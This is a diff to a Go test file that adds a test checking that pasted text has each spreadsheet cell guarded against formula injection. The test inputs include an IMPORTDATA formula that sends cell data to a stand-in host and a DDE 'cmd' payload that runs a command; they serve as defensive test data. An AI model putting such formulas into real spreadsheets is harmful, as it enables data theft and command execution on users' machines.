@@ -70,6 +70,32 @@ func TestWordsAloneThatASheetWouldWorkOutArePastedAsWords(t *testing.T) {
 	}
 }
 
+// A sheet makes a row of each line of words alone and a cell of each part
+// between tabs: every one of them is guarded (S5). A list in a document
+// gains no more apostrophes than its first line had: a line that begins
+// "- " or "+ " and calls nothing is left as it is.
+func TestEveryCellASheetWouldMakeOfWordsAloneIsGuarded(t *testing.T) {
+	cases := map[string]string{
+		"Total\n=IMPORTDATA(\"https://x/?\"&A1)": "Total\n'=IMPORTDATA(\"https://x/?\"&A1)",
+		"a\t=IMPORTDATA(\"x\")\r\nb\t@SUM(A1)":   "a\t'=IMPORTDATA(\"x\")\r\nb\t'@SUM(A1)",
+		"one\r-WEBSERVICE(\"x\")":                "one\r'-WEBSERVICE(\"x\")",
+		"one\n- WEBSERVICE(\"x\")":               "one\n'- WEBSERVICE(\"x\")",
+		"one\n+cmd|' /C calc'!A0":                "one\n'+cmd|' /C calc'!A0",
+		"Shopping:\n- milk\n- bread\n+ eggs":     "Shopping:\n- milk\n- bread\n+ eggs",
+		"- milk\n- bread":                        "'- milk\n- bread",
+		"total\t-12.5\n-3":                       "total\t-12.5\n-3",
+	}
+	for text, want := range cases {
+		plain, _, shape := pasteFlavours(notchAct{Text: text})
+		if plain != want {
+			t.Errorf("%q is pasted as %q, want %q", text, plain, want)
+		}
+		if shape != text {
+			t.Errorf("%q: the shape is taken from %q", text, shape)
+		}
+	}
+}
+
 func contains(s, part string) bool {
 	for i := 0; i+len(part) <= len(s); i++ {
 		if s[i:i+len(part)] == part {
